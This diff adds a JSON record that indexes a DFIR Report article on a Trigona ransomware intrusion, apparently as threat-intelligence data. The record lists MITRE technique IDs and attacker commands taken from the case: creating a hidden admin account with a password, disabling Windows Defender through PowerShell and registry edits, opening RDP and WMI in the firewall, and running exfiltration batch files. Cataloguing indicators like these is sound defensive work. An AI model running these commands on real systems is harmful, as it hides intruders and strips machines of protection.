@@ -1,0 +1,260 @@
+{
+ "id": "2024-01-29-dfir-report-buzzing-on-christmas-eve-trigona-ransomware-in-3-hours",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Buzzing on Christmas Eve: Trigona Ransomware in 3 Hours",
+ "url": "https://thedfirreport.com/2024/01/29/buzzing-on-christmas-eve-trigona-ransomware-in-3-hours/",
+ "published": "2024-01-29",
+ "summary": "Key Takeaways In late December 2022, we observed threat actors exploiting a publicly exposed Remote Desktop Protocol (RDP) host, leading to data exfiltration and the deployment of Trigona ransomware. On Christmas Eve, within just three hours of gaining initial access, the threat actors executed ransomware across the entire network. The threat actors employed a batch […]",
+ "techniques": [
+  "T1547.001",
+  "T1078",
+  "T1133",
+  "T1059.003",
+  "T1059.001",
+  "T1021.001",
+  "T1486",
+  "T1018",
+  "T1069.002",
+  "T1033",
+  "T1135",
+  "T1083",
+  "T1562.001",
+  "T1567.002",
+  "T1112",
+  "T1570",
+  "T1105"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user sys Taken1918 /add",
+   "program": "net.exe",
+   "section": "Local accounts"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup %AdmGroup% sys /add",
+   "program": "net.exe",
+   "section": "Local accounts"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup \"%RDPGroup%\" sys /add",
+   "program": "net.exe",
+   "section": "Local accounts"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net accounts /maxpwage:unlimited",
+   "program": "net.exe",
+   "section": "Local accounts"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup Administrators Support /add & net localgroup \\\"Remote Desktop Users\\\" Support /add",
+   "program": "net.exe",
+   "section": "Local accounts"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \\\"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\SpecialAccounts\\UserList\\\" /t REG_DWORD /f /d 0 /v Support\"",
+   "program": "reg.exe",
+   "truncated": true,
+   "section": "Local accounts"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "section": "Run Keys"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill /F /IM MSASCuiL.exe",
+   "program": "taskkill.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell Set-MpPreference -DisableRealtimeMonitoring $true",
+   "program": "powershell.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell Set-MpPreference -MAPSReporting 0",
+   "program": "powershell.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell Set-MpPreference -SubmitSamplesConsent 2",
+   "program": "powershell.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v \"HideSCAHealth\" /t REG_DWORD /d 0x1 /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKCU\\Software\\Policies\\Microsoft\\Windows\\Explorer\" /v \"DisableNotificationCenter\" /t REG_DWORD /d 0x1 /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG DELETE \"HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \"SecurityHealth\" /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v \"DisableAntiSpyware\" /t REG_DWORD /d 0x1 /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v \"AllowFastServiceStartup\" /t REG_DWORD /d 0x0 /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v \"ServiceKeepAlive\" /t REG_DWORD /d 0x0 /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" /v \"DisableIOAVProtection\" /t REG_DWORD /d 0x1 /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" /v \"DisableRealtimeMonitoring\" /t REG_DWORD /d 0x1 /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Spynet\" /v \"DisableBlockAtFirstSeen\" /t REG_DWORD /d 0x1 /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Spynet\" /v \"LocalSettingOverrideSpynetReporting\" /t REG_DWORD /d 0x0 /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Spynet\" /v \"SubmitSamplesConsent\" /t REG_DWORD /d 0x2 /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\UX Configuration\" /v \"NotificationSuppress\" /t REG_DWORD /d 0x1 /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\whoami.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "arp -a > ipall.txt",
+   "program": "arp.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "Ipconfig /all > ipinfo.txt",
+   "program": "ipconfig.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "netsh advfirewall firewall add rule name=\"rdp\" dir=in protocol=tcp localport=3389 action=allow",
+   "program": "netsh.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "netsh advfirewall firewall set rule group=\"windows management instrumentation (wmi)\" new enable=yes",
+   "program": "netsh.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\" /v fDenyTSConnections /t REG_DWORD /d 0 /f",
+   "program": "reg.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c \"C:\\Users\\Administrator\\Music\\start — копия.bat\"",
+   "program": "cmd.exe",
+   "section": "Exfiltration"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c \"C:\\Users\\Administrator\\Music\\start — копия — копия.bat\"",
+   "program": "cmd.exe",
+   "section": "Exfiltration"
+  }
+ ]
+}
